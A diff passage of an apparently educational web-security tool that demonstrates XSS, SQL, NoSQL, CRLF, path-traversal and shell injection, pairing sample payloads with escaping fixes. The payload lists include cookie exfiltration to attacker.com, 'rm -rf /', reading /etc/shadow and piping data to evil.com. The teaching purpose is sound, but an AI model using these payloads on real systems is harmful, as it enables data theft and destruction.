+    <p style="margin-bottom: 15px; line-height: 1.7;">In modern web development, the boundary between the client and server is increasingly blurred. As a Blue Team analyst or SOC operator, understanding where vulnerabilities are introduced is critical. Traditional Static Application Security Testing (SAST) tools often require heavy server-side processing or CI/CD pipeline integration, which can slow down rapid development cycles.</p>
+    <p style="margin-bottom: 15px; line-height: 1.7;">This is where client-side code scanning becomes a game-changer. By executing heuristic regex and abstract syntax tree (AST) pattern matching directly in the browser, developers can identify Cross-Site Scripting (XSS), insecure DOM manipulation (like unescaped innerHTML), and hardcoded secrets instantly. It brings security directly to the developer's workspace without compromising the privacy of proprietary code.</p>
   </article>
 
   <article style="margin-bottom: 30px;">
     <h3 style="font-size: 19px; margin-bottom: 10px; color: var(--ink);">2. Beyond Escaping: The True Defense Against SQL Injection</h3>
-    <p style="margin-bottom: 15px; line-height: 1.7;">Despite being one of the oldest web vulnerabilities, SQL Injection (SQLi) consistently appears on the OWASP Top 10 list. A common misconception among junior developers is that simply escaping quotation marks is enough to secure a database query. However, escaping is inherently flawed.</p>
+    <p style="margin-bottom: 15px; line-height: 1.7;">Despite being one of the oldest web vulnerabilities, SQL Injection (SQLi) consistently appears on the OWASP Top 10 list. A common misconception among junior developers is that simply escaping quotation marks is enough to secure a database query. However, escaping is inherently flawed.</p>
     <p style="margin-bottom: 15px; line-height: 1.7;">When user input is directly concatenated into a SQL statement, attackers can often bypass basic character filtering using encoding tricks, alternative injection vectors (like numeric fields that don't require quotes), or comment sequences (e.g., '-- or /*). For example, an attacker injecting into an unquoted integer parameter can execute unauthorized UNION SELECT queries regardless of how strictly quotes are filtered. The only robust, foolproof defense against SQLi is the use of Parameterized Queries (Prepared Statements).</p>
   </article>
 
   <article style="margin-bottom: 30px;">
-    <h3 style="font-size: 19px; margin-bottom: 10px; color: var(--ink);">3. From Labs to Real‑World SOC: Analyzing Malicious Traffic</h3>
+    <h3 style="font-size: 19px; margin-bottom: 10px; color: var(--ink);">3. From Labs to Real-World SOC: Analyzing Malicious Traffic</h3>
     <p style="margin-bottom: 15px; line-height: 1.7;">Transitioning from simulated environments to practical Security Operations Center (SOC) analysis requires a deep understanding of network traffic behavior. Attackers rarely strike without leaving a footprint. Recognizing the digital exhaust of reconnaissance tools is a fundamental skill for any defensive security professional.</p>
-    <p style="margin-bottom: 15px; line-height: 1.7;">When threat actors use tools like Gobuster, Wfuzz, or ffuf for directory fuzzing and forced browsing, they generate massive amounts of anomalous HTTP GET requests. Analyzing these patterns in traffic capture tools like Wireshark reveals distinctive signatures: high request rates from a single IP, sequential 404 Not Found errors, and predictable User‑Agent strings. By correlating logs and utilizing tools that parse raw PCAP data, analysts can reconstruct the attack chain and block threats early.</p>
+    <p style="margin-bottom: 15px; line-height: 1.7;">When threat actors use tools like Gobuster, Wfuzz, or ffuf for directory fuzzing and forced browsing, they generate massive amounts of anomalous HTTP GET requests. Analyzing these patterns in traffic capture tools like Wireshark reveals distinctive signatures: high request rates from a single IP, sequential 404 Not Found errors, and predictable User-Agent strings. By correlating logs and utilizing tools that parse raw PCAP data, analysts can reconstruct the attack chain and block threats early.</p>
   </article>
   
   <article>
-    <h3 style="font-size: 19px; margin-bottom: 10px; color: var(--ink);">4. Generate Content‑Security‑Policy (CSP) Headers</h3>
-    <p style="margin-bottom: 15px; line-height: 1.7;">Beyond static code analysis, Sanitize includes a robust Content‑Security‑Policy (CSP) Architect. Web application security relies heavily on correctly configured HTTP response headers. Our tool helps you generate production‑hardened, Level 3 CSP headers tailored to your specific application architecture, effectively mitigating XSS attacks, data exfiltration attempts, and UI redressing (clickjacking). Understanding sink contexts is crucial—our Context Playground dynamically demonstrates how the same untrusted payload requires vastly different sanitization methods depending on whether it lands in an HTML body, a JavaScript string, or a SQL database query.</p>
+    <h3 style="font-size: 19px; margin-bottom: 10px; color: var(--ink);">4. Generate Content-Security-Policy (CSP) Headers</h3>
+    <p style="margin-bottom: 15px; line-height: 1.7;">Beyond static code analysis, Sanitize includes a robust Content-Security-Policy (CSP) Architect. Web application security relies heavily on correctly configured HTTP response headers. Our tool helps you generate production-hardened, Level 3 CSP headers tailored to your specific application architecture, effectively mitigating XSS attacks, data exfiltration attempts, and UI redressing (clickjacking). Understanding sink contexts is crucial—our Context Playground dynamically demonstrates how the same untrusted payload requires vastly different sanitization methods depending on whether it lands in an HTML body, a JavaScript string, or a SQL database query.</p>
   </article>
 </section>
+</main>
+</div>
 
-  </main>
-  </div>
+<div id="toast">Copied to clipboard!</div>
 
-  <div id="toast">Copied to clipboard!</div>
+<script>
+/* ==================== CORE UTILITIES ==================== */
+function escapeHtml(s){
+ if(!s) return '';
+ return s.replace(/[&<>"']/g, c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
 
-  <script>
-    /* ==================== CORE UTILITIES ==================== */
-    function escapeHtml(s){
-     if(!s) return '';
-     return s.replace(/[&<>"']/g, c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
-    }
+function escapeHtmlAttr(s){
+ if(!s) return '';
+ return s.replace(/[&<>"'`=\/]/g, c=>({
+  '&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;','`':'&#96;','=':'&#61;','/':'&#47;'
+ }[c]));
+}
 
-    function escapeHtmlAttr(s){
-     if(!s) return '';
-     return s.replace(/[&<>"'`=\/]/g, c=>({
-      '&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;','`':'&#96;','=':'&#61;','/':'&#47;'
-     }[c]));
-    }
+function escapeJsString(s){
+ if(!s) return '""';
+ return JSON.stringify(s).replace(/</g,'\\u003c').replace(/>/g,'\\u003e');
+}
 
-    function escapeJsString(s){
-     if(!s) return '""';
-     return JSON.stringify(s).replace(/</g,'\\u003c').replace(/>/g,'\\u003e');
-    }
+function sanitizeCssValue(s){
+ if(!s) return '/* empty */';
+ return s.replace(/[\(\)'"<>\\;]/g, '_');
+}
 
-    function sanitizeCssValue(s){
-     if(!s) return '/* empty */';
-     return s.replace(/[\(\)'"<>\\;]/g, '_');
-    }
+function sanitizeFilename(s){
+ if(!s) return '(empty — reject)';
+ let c = s.replace(/[\x00-\x1f\x7f]/g,'');
+ c = c.replace(/[^A-Za-z0-9._-]/g,'_');
+ c = c.replace(/\.{2,}/g,'_');
+ c = c.replace(/^[._-]+/,'');
+ return c || '(empty after sanitizing — reject)';
+}
 
-    function sanitizeFilename(s){
-     if(!s) return '(empty — reject)';
-     let c = s.replace(/[\x00-\x1f\x7f]/g,'');
-     c = c.replace(/[^A-Za-z0-9._-]/g,'_');
-     c = c.replace(/\.{2,}/g,'_');
-     c = c.replace(/^[._-]+/,'');
-     return c || '(empty after sanitizing — reject)';
-    }
+function sanitizeHeaderValue(s){
+ if(!s) return '(empty)';
+ let c = s.replace(/[\r\n\x00]/g,'');
+ return c || '(empty after stripping CR/LF)';
+}
 
-    function sanitizeHeaderValue(s){
-     if(!s) return '(empty)';
-     let c = s.replace(/[\r\n\x00]/g,'');
-     return c || '(empty after stripping CR/LF)';
-    }
+function sanitizeLogLine(s){
+ if(!s) return '';
+ return s.replace(/[\r\n]/g,'\\n').replace(/[\x00-\x1f\x7f]/g,'');
+}
 
-    function sanitizeLogLine(s){
-     if(!s) return '';
-     return s.replace(/[\r\n]/g,'\\n').replace(/[\x00-\x1f\x7f]/g,'');
-    }
+ let toastTimer;
+ function showToast(msg){
+ const t = document.getElementById('toast');
+ t.textContent = msg;
+ t.style.opacity = '1';
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(()=>{ t.style.opacity='0'; }, 1600);
+}
 
-    let toastTimer;
-    function showToast(msg){
-     const t = document.getElementById('toast');
-     t.textContent = msg;
-     t.style.opacity = '1';
-     clearTimeout(toastTimer);
-     toastTimer = setTimeout(()=>{ t.style.opacity='0'; }, 1600);
-    }
-
-    /* ==================== CONTEXT PLAYGROUND ==================== */
-    const CTX = {
-     htmlBody:{
-      label:'HTML page body',
-      desc:'User text rendered inside DOM tags, e.g. a blog post, bio, or user comment.',
-      placeholder:'Nice profile! <script>alert(1)<\/script>',
-      payloads:[
-       {label:'Script injection', val:'<script>fetch("https://attacker.com/steal?c="+document.cookie)<\/script>'},
-       {label:'Image event handler', val:'<img src="invalid-image" onerror="alert(document.domain)">'},
-       {label:'SVG onload', val:'<svg/onload=alert("XSS")>'}
-      ],
-      before:'el.innerHTML = "', after:'"',
-      flagChars:['<','>','&','"',"'"],
-      safe: s => escapeHtml(s),
-      explain:'<b>Never build HTML markup by string concatenation.</b> Setting <code>.innerHTML</code> or interpolating into templates allows user input to inject executable <code>&lt;script&gt;</code> or event‑handler attributes (like <code>onerror</code>). Escaping turns characters into inert text nodes.',
-      code:`<span class="cm">// UNSAFE: user text is parsed as HTML markup</span>
+/* ==================== CONTEXT PLAYGROUND ==================== */
+const CTX = {
+ htmlBody:{
+  label:'HTML page body',
+  desc:'User text rendered inside DOM tags, e.g. a blog post, bio, or user comment.',
+  placeholder:'Nice profile! <script>alert(1)<\/script>',
+  payloads:[
+   {label:'Script injection', val:'<script>fetch("https://attacker.com/steal?c="+document.cookie)<\/script>'},
+   {label:'Image event handler', val:'<img src="invalid-image" onerror="alert(document.domain)">'},
+   {label:'SVG onload', val:'<svg/onload=alert("XSS")>'}
+  ],
+  before:'el.innerHTML = "', after:'"',
+  flagChars:['<','>','&','"',"'"],
+  safe: s => escapeHtml(s),
+  explain:'<b>Never build HTML markup by string concatenation.</b> Setting <code>.innerHTML</code> or interpolating into templates allows user input to inject executable <code>&lt;script&gt;</code> or event-handler attributes (like <code>onerror</code>). Escaping turns characters into inert text nodes.',
+  code:`<span class="cm">// UNSAFE: user text is parsed as HTML markup</span>
 el.innerHTML = userBio;
 
 <span class="cm">// SAFE: browser treats string purely as plain text</span>
 el.textContent = userBio;
 
 <span class="cm">// SAFE (if HTML is required): use DOMPurify library</span>
-el.innerHTML = DOMPurify.sanitize(userBio);`},
-     htmlAttr:{
-      label:'HTML attribute',
-      desc:'Text placed inside an HTML attribute value, e.g. <input value="..."> or <img alt="...">.',
-      placeholder:'x" onfocus="alert(1)" autofocus="',
-      payloads:[
-       {label:'Breakout + onfocus', val:'x" onfocus="alert(1)" autofocus="true'},
-       {label:'Javascript URI', val:'javascript:alert(1)'},
-       {label:'Backtick escape', val:'` onmouseover=`alert(1)'}
-      ],
-      before:'<img alt="', after:'" src="avatar.png">',
-      flagChars:['"',"'",'<','>','`','=','/'],
-      safe: s => escapeHtmlAttr(s),
-      explain:'<b>Attribute contexts need stricter escaping than body text.</b> An unescaped quote (or backtick) allows an attacker to close the current attribute and introduce new arbitrary attributes like <code>onfocus</code>, <code>onerror</code>, or <code>autofocus</code>.',
-      code:`<span class="cm">// UNSAFE: quote breaks out of attribute delimiter</span>
+el.innerHTML = DOMPurify.sanitize(userBio);`
+ },
+
+ htmlAttr:{
+  label:'HTML attribute',
+  desc:'Text placed inside an HTML attribute value, e.g. <input value="..."> or <img alt="...">.',
+  placeholder:'x" onfocus="alert(1)" autofocus="',
+  payloads:[
+   {label:'Breakout + onfocus', val:'x" onfocus="alert(1)" autofocus="true'},
+   {label:'Javascript URI', val:'javascript:alert(1)'},
+   {label:'Backtick escape', val:'` onmouseover=`alert(1)'}
+  ],
+  before:'<img alt="', after:'" src="avatar.png">',
+  flagChars:['"',"'",'<','>','`','=','/'],
+  safe: s => escapeHtmlAttr(s),
+  explain:'<b>Attribute contexts need stricter escaping than body text.</b> An unescaped quote (or backtick) allows an attacker to close the current attribute and introduce new arbitrary attributes like <code>onfocus</code>, <code>onerror</code>, or <code>autofocus</code>.',
+  code:`<span class="cm">// UNSAFE: quote breaks out of attribute delimiter</span>
 html += '&lt;img alt="' + userAlt + '" src="avatar.png"&gt;';
 
 <span class="cm">// SAFE: use native DOM property assignment</span>
 imgElement.alt = userAlt;
 
-<span class="cm">// SAFE: attribute‑aware entity escaping</span>
-html += '&lt;img alt="' + escapeHtmlAttr(userAlt) + '" src="avatar.png"&gt;'`},
-     jsString:{
-      label:'Inline JS script variable',
-      desc:'Server‑side rendering where dynamic values are directly embedded inside a <script> block.',
-      placeholder:'admin"; alert("pwned");//',
-      payloads:[
-       {label:'String breakout', val:'test"; alert(1);//'},
-       {label:'Tag closing attack', val:'<\/script><script>alert("XSS")<\/script>'}
-      ],
-      before:'<script>let currentUser = "', after:'";<\/script>',
-      flagChars:['"',"'",'\\','<','>','/','\n','\r',';'],
-      safe: s => escapeJsString(s),
-      explain:'<b>Standard HTML escaping DOES NOT protect inside &lt;script&gt; tags!</b> Browsers switch to the JavaScript tokenizer inside script blocks. An attacker can close the string with <code>"</code> or prematurely terminate the script with <code>&lt;/script&gt;</code>. Use JSON serialization with unicode angle brackets (<code>\\u003c</code>).',
-      code:`<span class="cm">// UNSAFE: HTML escaping is completely useless in script context</span>
+<span class="cm">// SAFE: attribute-aware entity escaping</span>
+html += '&lt;img alt="' + escapeHtmlAttr(userAlt) + '" src="avatar.png"&gt;';`
+ },
+
+ jsString:{
+  label:'Inline JS script variable',
+  desc:'Server-side rendering where dynamic values are directly embedded inside a <script> block.',
+  placeholder:'admin"; alert("pwned");//',
+  payloads:[
+   {label:'String breakout', val:'test"; alert(1);//'},
+   {label:'Tag closing attack', val:'<\/script><script>alert("XSS")<\/script>'}
+  ],
+  before:'<script>let currentUser = "', after:'";<\/script>',
+  flagChars:['"',"'",'\\','<','>','/','\n','\r',';'],
+  safe: s => escapeJsString(s),
+  explain:'<b>Standard HTML escaping DOES NOT protect inside &lt;script&gt; tags!</b> Browsers switch to the JavaScript tokenizer inside script blocks. An attacker can close the string with <code>"</code> or prematurely terminate the script with <code>&lt;/script&gt;</code>. Use JSON serialization with unicode angle brackets (<code>\\u003c</code>).',
+  code:`<span class="cm">// UNSAFE: HTML escaping is completely useless in script context</span>
 &lt;script&gt;let user = "&lt;%= escapeHtml(userInput) %&gt;";&lt;/script&gt;
 
 <span class="cm">// SAFE: use JSON.stringify and escape HTML tag brackets</span>
 &lt;script&gt;let user = &lt;%- JSON.stringify(userInput).replace(/&lt;/g, '\\\\u003c') %&gt;;&lt;/script&gt;
 
 <span class="cm">// BEST: Serve data via REST/JSON API or dataset attribute</span>
-&lt;div id="user-data" data-user="&lt;%= escapeHtmlAttr(JSON.stringify(user)) %&gt;"&gt;&lt;/div&gt;'`},
+&lt;div id="user-data" data-user="&lt;%= escapeHtmlAttr(JSON.stringify(user)) %&gt;"&gt;&lt;/div&gt;`
+ },
 
-     cssStyle:{
-      label:'CSS / Style attribute',
-      desc:'Dynamic input interpolated into a style tag or style attribute (e.g. custom user themes).',
-      placeholder:'red; background-image: url("javascript:alert(1)");',
-      payloads:[
-       {label:'URL script/exfil', val:'url("https://attacker.com/log?key=" + document.cookie)'},
-       {label:'Style breakout', val:'red; } body { display:none; }'}
-      ],
-      before:'<div style="color: ', after:';">Custom Theme</div>',
-      flagChars:[';',':','(',')','"','\'','\\','<','>'],
-      safe: s => sanitizeCssValue(s),
-      explain:'<b>CSS is an executable context in older browsers and a major vector for CSS exfiltration.</b> Unsanitized style injection lets attackers leak CSRF tokens or execute code via legacy <code>expression()</code> or CSS <code>url()</code> references.',
-      code:`<span class="cm">// UNSAFE: attacker can alter entire page styling or exfiltrate characters</span>
+ cssStyle:{
+  label:'CSS / Style attribute',
+  desc:'Dynamic input interpolated into a style tag or style attribute (e.g. custom user themes).',
+  placeholder:'red; background-image: url("javascript:alert(1)");',
+  payloads:[
+   {label:'URL script/exfil', val:'url("https://attacker.com/log?key=" + document.cookie)'},
+   {label:'Style breakout', val:'red; } body { display:none; }'}
+  ],
+  before:'<div style="color: ', after:';">Custom Theme</div>',
+  flagChars:[';',':','(',')','"','\'','\\','<','>'],
+  safe: s => sanitizeCssValue(s),
+  explain:'<b>CSS is an executable context in older browsers and a major vector for CSS exfiltration.</b> Unsanitized style injection lets attackers leak CSRF tokens or execute code via legacy <code>expression()</code> or CSS <code>url()</code> references.',
+  code:`<span class="cm">// UNSAFE: attacker can alter entire page styling or exfiltrate characters</span>
 element.setAttribute("style", "color: " + userColor);
 
 <span class="cm">// SAFE: strict allowlist of accepted CSS colors / values</span>
 const ALLOWED_COLORS = ['red', 'blue', 'green', '#333333'];
-element.style.color = ALLOWED_COLORS.includes(userColor) ? userColor : 'black';`},
+element.style.color = ALLOWED_COLORS.includes(userColor) ? userColor : 'black';`
+ },
 
-     url:{
-      label:'URL query parameter',
-      desc:'Text appended into URLs or redirect endpoints.',
-      placeholder:'search query & filter=admin#action',
-      payloads:[
-       {label:'Parameter override', val:'search & role=superadmin&debug=1'},
-       {label:'Fragment injection', val:'data#sensitive-view'},
-       {label:'Javascript protocol', val:'javascript:alert(1)'}
-      ],
-      before:'/api/search?q=', after:'&format=json',
-      flagChars:['&','?','#','/',' ','=',':'],
-      safe: s => encodeURIComponent(s),
-      explain:'<b>Unencoded values alter the parsed structure of query parameters.</b> Injected <code>&amp;</code> or <code>#</code> characters introduce fake query keys or truncate tracking. Always wrap query parameters with <code>encodeURIComponent()</code>.',
-      code:`<span class="cm">// UNSAFE: query delimiter injection</span>
+ url:{
+  label:'URL query parameter',
+  desc:'Text appended into URLs or redirect endpoints.',
+  placeholder:'search query & filter=admin#action',
+  payloads:[
+   {label:'Parameter override', val:'search & role=superadmin&debug=1'},
+   {label:'Fragment injection', val:'data#sensitive-view'},
+   {label:'Javascript protocol', val:'javascript:alert(1)'}
+  ],
+  before:'/api/search?q=', after:'&format=json',
+  flagChars:['&','?','#','/',' ','=',':'],
+  safe: s => encodeURIComponent(s),
+  explain:'<b>Unencoded values alter the parsed structure of query parameters.</b> Injected <code>&amp;</code> or <code>#</code> characters introduce fake query keys or truncate tracking. Always wrap query parameters with <code>encodeURIComponent()</code>.',
+  code:`<span class="cm">// UNSAFE: query delimiter injection</span>
 const url = '/search?q=' + userQuery + '&page=1';
 
 <span class="cm">// SAFE: correctly percent-encode parameter components</span>
-const url = '/search?q=' + encodeURIComponent(userQuery) + '&page=1';`},
+const url = '/search?q=' + encodeURIComponent(userQuery) + '&page=1';`
+ },
 
-     header:{
-      label:'HTTP response header (CRLF)',
-      desc:'Text passed into response headers like Set-Cookie, Location, or Content-Disposition.',
-      placeholder:'report.pdf\r\nSet-Cookie: session=hijacked; Path=/',
-      payloads:[
-       {label:'Cookie injection', val:'invoice.pdf\r\nSet-Cookie: token=malicious; HttpOnly=false'},
-       {label:'HTTP Response Splitting', val:'test\r\n\r\nHTTP/1.1 200 OK\r\nContent-Type: text/html\r\n\r\n<h1>Defaced</h1>'}
-      ],
-      before:'Content-Disposition: attachment; filename=', after:'',
-      flagChars:['\n','\r',':'],
-      safe: s => sanitizeHeaderValue(s),
-      explain:'<b>Header values must never contain CR (\\r) or LF (\\n).</b> Line breaks delimit HTTP headers. An embedded newline allows an attacker to inject arbitrary headers (such as fake cookies) or split the HTTP response completely.',
-      code:`<span class="cm">// UNSAFE: raw newline injects headers</span>
+ header:{
+  label:'HTTP response header (CRLF)',
+  desc:'Text passed into response headers like Set-Cookie, Location, or Content-Disposition.',
+  placeholder:'report.pdf\r\nSet-Cookie: session=hijacked; Path=/',
+  payloads:[
+   {label:'Cookie injection', val:'invoice.pdf\r\nSet-Cookie: token=malicious; HttpOnly=false'},
+   {label:'HTTP Response Splitting', val:'test\r\n\r\nHTTP/1.1 200 OK\r\nContent-Type: text/html\r\n\r\n<h1>Defaced</h1>'}
+  ],
+  before:'Content-Disposition: attachment; filename=', after:'',
+  flagChars:['\n','\r',':'],
+  safe: s => sanitizeHeaderValue(s),
+  explain:'<b>Header values must never contain CR (\\r) or LF (\\n).</b> Line breaks delimit HTTP headers. An embedded newline allows an attacker to inject arbitrary headers (such as fake cookies) or split the HTTP response completely.',
+  code:`<span class="cm">// UNSAFE: raw newline injects headers</span>
 res.setHeader('Content-Disposition', \`attachment; filename=\${filename}\`);
 
 <span class="cm">// SAFE: strip all CR and LF characters before setting header</span>
 const clean = filename.replace(/[\\r\\n]/g, '');
-res.setHeader('Content-Disposition', \`attachment; filename=\${clean}\`);`},
-     sql:{
-      label:'SQL database query',
-      desc:'User input used in queries to filter or retrieve records.',
-      placeholder:"o'brien' OR '1'='1",
-      payloads:[
-       {label:'Classic Auth Bypass', val:"admin' OR 1=1 --"},
-       {label:'UNION data leak', val:"' UNION SELECT null, username, password FROM users --"},
-       {label:'Stacked statement', val:"1; DROP TABLE logs; --"}
-      ],
-      before:"SELECT * FROM users WHERE username = '", after:"' AND active = 1;",
-      flagChars:["'",'"',';','-','/','*','#','\\'],
-      safe: s => `SELECT * FROM users WHERE username = ? AND active = 1;\n-- Parameter binding array: [${JSON.stringify(s)}]`,
-      explain:'<b>Quote escaping is NOT the solution — Parameterization is.</b> Attackers bypass manual escaping via character encoding mismatches, comment sequences, or numerical fields. Bound parameters separate query code from data at the database protocol driver level.',
-      code:`<span class="cm">// UNSAFE: dynamic string concatenation</span>
+res.setHeader('Content-Disposition', \`attachment; filename=\${clean}\`);`
+ },
+
+ sql:{
+  label:'SQL database query',
+  desc:'User input used in queries to filter or retrieve records.',
+  placeholder:"o'brien' OR '1'='1",
+  payloads:[
+   {label:'Classic Auth Bypass', val:"admin' OR 1=1 --"},
+   {label:'UNION data leak', val:"' UNION SELECT null, username, password FROM users --"},
+   {label:'Stacked statement', val:"1; DROP TABLE logs; --"}
+  ],
+  before:"SELECT * FROM users WHERE username = '", after:"' AND active = 1;",
+  flagChars:["'",'"',';','-','/','*','#','\\'],
+  safe: s => `SELECT * FROM users WHERE username = ? AND active = 1;\n-- Parameter binding array: [${JSON.stringify(s)}]`,
+  explain:'<b>Quote escaping is NOT the solution — Parameterization is.</b> Attackers bypass manual escaping via character encoding mismatches, comment sequences, or numerical fields. Bound parameters separate query code from data at the database protocol driver level.',
+  code:`<span class="cm">// UNSAFE: dynamic string concatenation</span>
 db.query("SELECT * FROM users WHERE username = '" + req.body.username + "'");
 
 <span class="cm">// SAFE: Prepared statements with bound parameters</span>
-db.query("SELECT * FROM users WHERE username = ?", [req.body.username]);`},
+db.query("SELECT * FROM users WHERE username = ?", [req.body.username]);`
+ },
 
-     nosql:{
-      label:'NoSQL filter (type confusion)',
-      desc:'Values directly extracted from parsed JSON request bodies into document queries.',
-      placeholder:'{"$ne": null}',
-      payloads:[
-       {label:'$ne password bypass', val:'{"$ne": null}'},
-       {label:'$gt comparison', val:'{"$gt": ""}'},
-       {label:'$regex evaluation', val:'{"$regex": "^admin"}'}
-      ],
-      before:'db.users.find({ username: ', after:' })',
-      flagChars:['$','{','}',':','"',"'",'[',']'],
-      note: s => {
-       if(!s) return null;
-       try{
-        const parsed = JSON.parse(s);
-        const t = Array.isArray(parsed) ? 'array' : typeof parsed;
-        return (t === 'object' && parsed !== null)
-         ? `⚠️ Parsed as an <b>Object</b>, not a primitive string. NoSQL engines treat keys starting with <code>$</code> as query operators, altering query logic.`
-         : `Parsed as a primitive <b>${t}</b>. Still enforce explicit type validation.`;
-       }catch(e){
-        return `Plain text input: <code>${escapeHtml(s)}</code>`;
-       }
-      },
-      safe: s => {
-       let parsed; try{ parsed = JSON.parse(s); } catch(e){ parsed = s; }
-       const shape = (typeof parsed==='object' && parsed!==null) ? JSON.stringify(parsed) : String(parsed);
-       return `db.users.find({ username: String(req.body.username) })\n// Primitive coerced: ${JSON.stringify(shape)}`;
-      },
-      explain:'<b>NoSQL injection frequently occurs from type confusion.</b> When Express parses JSON, fields can arrive as nested objects instead of strings. MongoDB interprets <code>{"$ne": null}</code> as "not equal to null", authenticating without a valid password.',
-      code:`<span class="cm">// UNSAFE: untyped JSON parameter passed into query</span>
+ nosql:{
+  label:'NoSQL filter (type confusion)',
+  desc:'Values directly extracted from parsed JSON request bodies into document queries.',
+  placeholder:'{"$ne": null}',
+  payloads:[
+   {label:'$ne password bypass', val:'{"$ne": null}'},
+   {label:'$gt comparison', val:'{"$gt": ""}'},
+   {label:'$regex evaluation', val:'{"$regex": "^admin"}'}
+  ],
+  before:'db.users.find({ username: ', after:' })',
+  flagChars:['$','{','}',':','"',"'",'[',']'],
+  note: s => {
+   if(!s) return null;
+   try{
+    const parsed = JSON.parse(s);
+    const t = Array.isArray(parsed) ? 'array' : typeof parsed;
+    return (t === 'object' && parsed !== null)
+     ? `⚠️ Parsed as an <b>Object</b>, not a primitive string. NoSQL engines treat keys starting with <code>$</code> as query operators, altering query logic.`
+     : `Parsed as a primitive <b>${t}</b>. Still enforce explicit type validation.`;
+   }catch(e){
+    return `Plain text input: <code>${escapeHtml(s)}</code>`;
+   }
+  },
+  safe: s => {
+   let parsed; try{ parsed = JSON.parse(s); } catch(e){ parsed = s; }
+   const shape = (typeof parsed==='object' && parsed!==null) ? JSON.stringify(parsed) : String(parsed);
+   return `db.users.find({ username: String(req.body.username) })\n// Primitive coerced: ${JSON.stringify(shape)}`;
+  },
+  explain:'<b>NoSQL injection frequently occurs from type confusion.</b> When Express parses JSON, fields can arrive as nested objects instead of strings. MongoDB interprets <code>{"$ne": null}</code> as "not equal to null", authenticating without a valid password.',
+  code:`<span class="cm">// UNSAFE: untyped JSON parameter passed into query</span>
 db.users.findOne({ username: req.body.username, password: req.body.password });
 
 <span class="cm">// SAFE: explicitly cast to string and validate shape</span>
 const username = String(req.body.username || '');
 const password = String(req.body.password || '');
-db.users.findOne({ username, password });`},
+db.users.findOne({ username, password });`
+ },
 
-     json:{
-      label:'JSON string construction',
-      desc:'Manually assembling JSON strings instead of using serializers.',
-      placeholder:'hello", "isAdmin": true, "msg": "bye',
-      payloads:[
-       {label:'Key injection', val:'user", "role": "admin", "verified": true, "x": "1'},
-       {label:'Syntax breaker', val:'unclosed quote \\" and backslash \\'}
-      ],
-      before:'{"name": "', after:'", "status": "active"}',
-      flagChars:['"','\\','\n','\r','\t'],
-      safe: s => JSON.stringify({ name: s, status: "active" }, null, 2),
-      explain:'<b>Never build JSON strings by hand concatenation.</b> Injected quotation marks and commas inject additional JSON keys (such as <code>"role": "admin"</code>) or break JSON parsing altogether. Always construct an object and use <code>JSON.stringify()</code>.',
-      code:`<span class="cm">// UNSAFE: hand-rolled string concatenation</span>
+ json:{
+  label:'JSON string construction',
+  desc:'Manually assembling JSON strings instead of using serializers.',
+  placeholder:'hello", "isAdmin": true, "msg": "bye',
+  payloads:[
+   {label:'Key injection', val:'user", "role": "admin", "verified": true, "x": "1'},
+   {label:'Syntax breaker', val:'unclosed quote \\" and backslash \\'}
+  ],
+  before:'{"name": "', after:'", "status": "active"}',
+  flagChars:['"','\\','\n','\r','\t'],
+  safe: s => JSON.stringify({ name: s, status: "active" }, null, 2),
+  explain:'<b>Never build JSON strings by hand concatenation.</b> Injected quotation marks and commas inject additional JSON keys (such as <code>"role": "admin"</code>) or break JSON parsing altogether. Always construct an object and use <code>JSON.stringify()</code>.',
+  code:`<span class="cm">// UNSAFE: hand-rolled string concatenation</span>
 const payload = '{"name": "' + name + '", "status": "active"}';
 
 <span class="cm">// SAFE: use native JSON serializer</span>
-const payload = JSON.stringify({ name, status: "active" });`},
+const payload = JSON.stringify({ name, status: "active" });`
+ },
 
-     filename:{
-      label:'Filesystem path / upload',
-      desc:'File paths constructed from user uploads or query downloads.',
-      placeholder:'../../../../etc/passwd',
-      payloads:[
-       {label:'Linux Path Traversal', val:'../../../../etc/passwd'},
-       {label:'Windows Path Traversal', val:'..\\..\\..\\Windows\\System32\\drivers\\etc\\hosts'},
-       {label:'Null byte injection', val:'report.pdf\x00.exe'}
-      ],
-      before:'fs.readFile("/var/www/uploads/', after:'")',
-      flagChars:['.','/','\\',':','\x00'],
-      safe: s => sanitizeFilename(s),
-      explain:'<b>Directory traversal escapes intended storage boundaries.</b> Sequences like <code>../</code> allow reading arbitrary system configuration and secrets. Strip traversal sequences, allowlist safe characters, and enforce path containment.',
-      code:`<span class="cm">// UNSAFE: user input controls the filesystem target</span>
+ filename:{
+  label:'Filesystem path / upload',
+  desc:'File paths constructed from user uploads or query downloads.',
+  placeholder:'../../../../etc/passwd',
+  payloads:[
+   {label:'Linux Path Traversal', val:'../../../../etc/passwd'},
+   {label:'Windows Path Traversal', val:'..\\..\\..\\Windows\\System32\\drivers\\etc\\hosts'},
+   {label:'Null byte injection', val:'report.pdf\x00.exe'}
+  ],
+  before:'fs.readFile("/var/www/uploads/', after:'")',
+  flagChars:['.','/','\\',':','\x00'],
+  safe: s => sanitizeFilename(s),
+  explain:'<b>Directory traversal escapes intended storage boundaries.</b> Sequences like <code>../</code> allow reading arbitrary system configuration and secrets. Strip traversal sequences, allowlist safe characters, and enforce path containment.',
+  code:`<span class="cm">// UNSAFE: user input controls the filesystem target</span>
 const filepath = path.join('/var/www/uploads', req.query.file);
 fs.readFile(filepath, ...);
 
@@ -640,706 +755,1359 @@ const safeName = path.basename(req.query.file).replace(/[^a-zA-Z0-9._-]/g, '_');
 const fullPath = path.resolve('/var/www/uploads', safeName);
 if (!fullPath.startsWith('/var/www/uploads')) {
   throw new Error('Access denied: Path Traversal Detected');
-}`},
+}`
+ },
 
-     shell:{
-      label:'Shell command execution',
-      desc:'Commands executed via system shells (exec, system, popen).',
-      placeholder:'report.txt; rm -rf /; echo',
-      payloads:[
-       {label:'Semicolon command chaining', val:'file.pdf; cat /etc/shadow'},
-       {label:'Pipe injection', val:'data.csv | curl -X POST http://evil.com -d @-'},
-       {label:'Backtick execution', val:'`reboot`'}
-      ],
-      before:'exec("convert ', after:' thumbnail.jpg")',
-      flagChars:[';','|','&','$','`','>','<','\n','\r','\\','(',')'],
-      safe: s => `execFile("convert", [${JSON.stringify(s)}, "thumbnail.jpg"])`,
